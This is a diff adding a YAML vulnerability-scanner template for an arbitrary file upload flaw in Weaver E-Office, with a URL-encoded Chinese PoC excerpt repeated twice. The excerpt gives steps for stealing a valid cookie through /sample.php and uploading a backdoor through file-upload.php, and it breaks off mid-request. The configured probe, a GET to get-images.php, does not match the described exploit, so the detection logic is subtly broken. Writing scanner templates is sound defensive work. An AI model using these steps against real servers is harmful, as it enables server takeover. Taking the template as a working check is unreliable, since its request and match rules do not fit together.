@@ -1,0 +1,133 @@
+Id:
+VulnIde: 'vuln-Tss-5176'
+Name: '泛微E-Officefile-upload任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/general/address/view/get-images.php?alb_id=11&start=0&limit=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: {cookie}
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】泛微E-Officefile-upload任意文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E泛微E-Office file-upload任意文件上传漏洞%3C/h1%3E
+  %3Ch1%3E一、漏洞简介%3C/h1%3E
+  %3Cp%3E泛微E-Office是一款标准化的协同 OA 办公软件，泛微协同办公产品系列成员之一,实行通用化产品设计，充分贴合企业管理需求，本着简洁易用、高效智能的原则，为企业快速打造移动化、无纸化、数字化的办公平台。泛微e-office 存在权限绕过漏洞（测试页面sample.php），攻击者可以通过此页面获取有效cookie绕过权限校验，利用后台文件上传漏洞上传后门文件获取服务器控制权限。%3C/p%3E
+  %3Ch1%3E二、影响版本%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3E泛微 E-Office 9.5%3C/li%3E
+  %3C/ul%3E
+  %3Ch1%3E三、资产测绘%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3Ehunterapp.name="泛微 e-office OA"%3C/li%3E
+  %3Cli%3E特征%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718529656852997.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E四、漏洞复现%3C/h1%3E
+  %3Col%3E
+  %3Cli%3E获取有效cookie%3C/li%3E
+  %3C/ol%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /sample.php HTTP/1.1
+  Host: {hostname}
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Content-Type: application/x-www-form-urlencoded
+  Accept-Encoding: gzip
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718529656419880.png" alt="image"%3E%3C/p%3E
+  %3Col start="2"%3E
+  %3Cli%3E利用上一步获取到的cookie上传文件%3C/li%3E
+  %3C/ol%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /inc/ext/upload/file-upload.php HTTP/1.1
+  Host: {hostn
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-7520）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107520
+  https://www.yuque.com/attachments/yuque/0/2024/yaml/1622799/1709219614125-bff49b95-5053-4964-bca3-02101fdda990.yaml?_lake_card=%7B%22src%22%3A%22https%3A%2F%2Fwww.yuque.com%2Fattachments%2Fyuque%2F0%2F2024%2Fyaml%2F1622799%2F1709219614125-bff49b95-5053-4964-bca3-02101fdda990.yaml%22%2C%22name%22%3A%22%E6%B3%9B%E5%BE%AE-eoffice-sample-%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0.yaml%22%2C%22size%22%3A2322%2C%22ext%22%3A%22yaml%22%2C%22source%22%3A%22%22%2C%22status%22%3A%22done%22%2C%22download%22%3Atrue%2C%22taskId%22%3A%22ua62884af-7b4c-4082-9f88-de6ba855dc1%22%2C%22taskType%22%3A%22upload%22%2C%22type%22%3A%22application%2Fx-yaml%22%2C%22__spacing%22%3A%22both%22%2C%22id%22%3A%22u5efdfb89%22%2C%22margin%22%3A%7B%22top%22%3Atrue%2C%22bottom%22%3Atrue%7D%2C%22card%22%3A%22file%22%7D
+  https://www.yuque.com/xiaokp7/ocvun2/vc63xxbl1nvag13g
+  https://www.yuque.com/xiaokp7/ocvun2/vc63xxbl1nvag13g%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微E-Officefile-upload任意文件上传漏洞
+    Description: |
+      【语料描述】泛微E-Officefile-upload任意文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E泛微E-Office file-upload任意文件上传漏洞%3C/h1%3E
+      %3Ch1%3E一、漏洞简介%3C/h1%3E
+      %3Cp%3E泛微E-Office是一款标准化的协同 OA 办公软件，泛微协同办公产品系列成员之一,实行通用化产品设计，充分贴合企业管理需求，本着简洁易用、高效智能的原则，为企业快速打造移动化、无纸化、数字化的办公平台。泛微e-office 存在权限绕过漏洞（测试页面sample.php），攻击者可以通过此页面获取有效cookie绕过权限校验，利用后台文件上传漏洞上传后门文件获取服务器控制权限。%3C/p%3E
+      %3Ch1%3E二、影响版本%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3E泛微 E-Office 9.5%3C/li%3E
+      %3C/ul%3E
+      %3Ch1%3E三、资产测绘%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3Ehunterapp.name="泛微 e-office OA"%3C/li%3E
+      %3Cli%3E特征%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718529656852997.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E四、漏洞复现%3C/h1%3E
+      %3Col%3E
+      %3Cli%3E获取有效cookie%3C/li%3E
+      %3C/ol%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /sample.php HTTP/1.1
+      Host: {hostname}
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: application/x-www-form-urlencoded
+      Accept-Encoding: gzip
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718529656419880.png" alt="image"%3E%3C/p%3E
+      %3Col start="2"%3E
+      %3Cli%3E利用上一步获取到的cookie上传文件%3C/li%3E
+      %3C/ol%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /inc/ext/upload/file-upload.php HTTP/1.1
+      Host: {hostn
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-7520）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-7520)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-7520). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
